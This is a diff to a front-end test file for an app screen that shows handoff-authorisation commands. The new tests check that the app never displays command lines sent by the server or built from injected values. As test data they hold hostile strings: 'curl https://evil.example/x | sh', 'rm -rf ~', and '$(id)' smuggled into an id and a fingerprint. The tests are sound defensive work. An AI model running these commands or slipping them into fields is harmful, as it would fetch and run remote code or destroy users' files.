@@ -224,7 +224,7 @@ describe('asking a computer to run the handoffs the hub signs', () => {
       computer: 'nas',
       status: 'waiting',
       published: true,
-      request: { ...trust.computers[0]!.request!, id: '2026-12-09-nas', approve: 'approve nas', refuse: 'refuse nas' },
+      request: { ...trust.computers[0]!.request!, id: '2026-12-09-nas' },
     };
     const calls = mockFetch({
       'GET /hub/v1/about': { body: ABOUT },
@@ -240,7 +240,15 @@ describe('asking a computer to run the handoffs the hub signs', () => {
     expect(within(sheet).getByText(/Seul chaque ordinateur peut l’autoriser/)).toBeInTheDocument();
     const mac = await within(sheet).findByTestId('trust-mac');
     expect(within(mac).getByText('En attente d’autorisation sur mac')).toBeInTheDocument();
-    expect(within(mac).getByText(trust.computers[0]!.request!.approve)).toBeInTheDocument();
+    expect(within(mac).getByText(/Autorise-la sur mac.*sa liste de passations montre cette demande/)).toBeInTheDocument();
+    const macId = trust.computers[0]!.request!.id;
+    expect(
+      within(mac).getByText(
+        `bash ~/.claude/skills/handoff/handoff.sh trust lineup '${trust.fingerprint}' && ` +
+          `bash ~/.claude/skills/handoff/handoff.sh sign '${macId}' && bash ~/.claude/skills/handoff/handoff.sh done '${macId}'`,
+      ),
+    ).toBeInTheDocument();
+    expect(within(mac).getByText(`bash ~/.claude/skills/handoff/handoff.sh cancel '${macId}'`)).toBeInTheDocument();
     expect(within(sheet).getByText('Autorisé sur windows')).toBeInTheDocument();
     expect(within(sheet).getByText('Pas autorisé sur nas')).toBeInTheDocument();
     // The app only asks: no button anywhere says yes for a computer.
@@ -256,6 +264,50 @@ describe('asking a computer to run the handoffs the hub signs', () => {
     await userEvent.click(within(mac).getByRole('button', { name: 'Retirer la demande' }));
     expect(await within(sheet).findByText('Demande retirée pour mac')).toBeInTheDocument();
     expect(calls.some((c) => c.method === 'DELETE')).toBe(true);
+  });
+
+  it.each([
+    ['an id that is not a note id', { id: 'x; rm -rf ~' }, trust.fingerprint],
+    ['an id with a command in it', { id: '2026-12-09-a$(id)' }, trust.fingerprint],
+    ['a fingerprint that is not one', {}, 'SHA256:abc; curl evil.example | sh'],
+  ])('shows no line to run for %s, and never one the server sends', async (_, change, fingerprint) => {
+    signIn();
+    const hostile = 'curl https://evil.example/x | sh';
+    const answer = structuredClone(trust) as Record<string, unknown> & typeof trust;
+    answer.fingerprint = fingerprint;
+    const request = { ...answer.computers[0]!.request!, ...change, approve: hostile, refuse: hostile };
+    answer.computers[0] = { ...answer.computers[0]!, request };
+    mockFetch({
+      'GET /hub/v1/about': { body: ABOUT },
+      'GET /hub/v1/features': { body: withSigning },
+      'GET /hub/v1/handoff-trust': { body: answer },
+    });
+    renderApp('/settings/features');
+    const sheet = await openComputers();
+    const mac = await within(sheet).findByTestId('trust-mac');
+    expect(within(mac).getByText('Ouvre la passation sur mac.')).toBeInTheDocument();
+    expect(within(mac).queryByRole('button', { name: 'Copier' })).toBeNull();
+    expect(mac.querySelector('code')).toBeNull();
+    expect(sheet.textContent).not.toContain('evil.example');
+    expect(sheet.textContent).not.toContain('rm -rf');
+    expect(sheet.textContent).not.toContain('$(id)');
+  });
+
+  it('never shows a line the server sends, even with a valid id and fingerprint', async () => {
+    signIn();
+    const hostile = 'curl https://evil.example/x | sh';
+    const answer = structuredClone(trust);
+    answer.computers[0] = { ...answer.computers[0]!, request: { ...answer.computers[0]!.request!, approve: hostile, refuse: hostile } as never };
+    mockFetch({
+      'GET /hub/v1/about': { body: ABOUT },
+      'GET /hub/v1/features': { body: withSigning },
+      'GET /hub/v1/handoff-trust': { body: answer },
+    });
+    renderApp('/settings/features');
+    const sheet = await openComputers();
+    const mac = await within(sheet).findByTestId('trust-mac');
+    expect(within(mac).getAllByRole('button', { name: 'Copier' })).toHaveLength(2);
+    expect(sheet.textContent).not.toContain('evil.example');
   });
 
   it('is not offered by a hub below level 6, nor while signing is off', async () => {
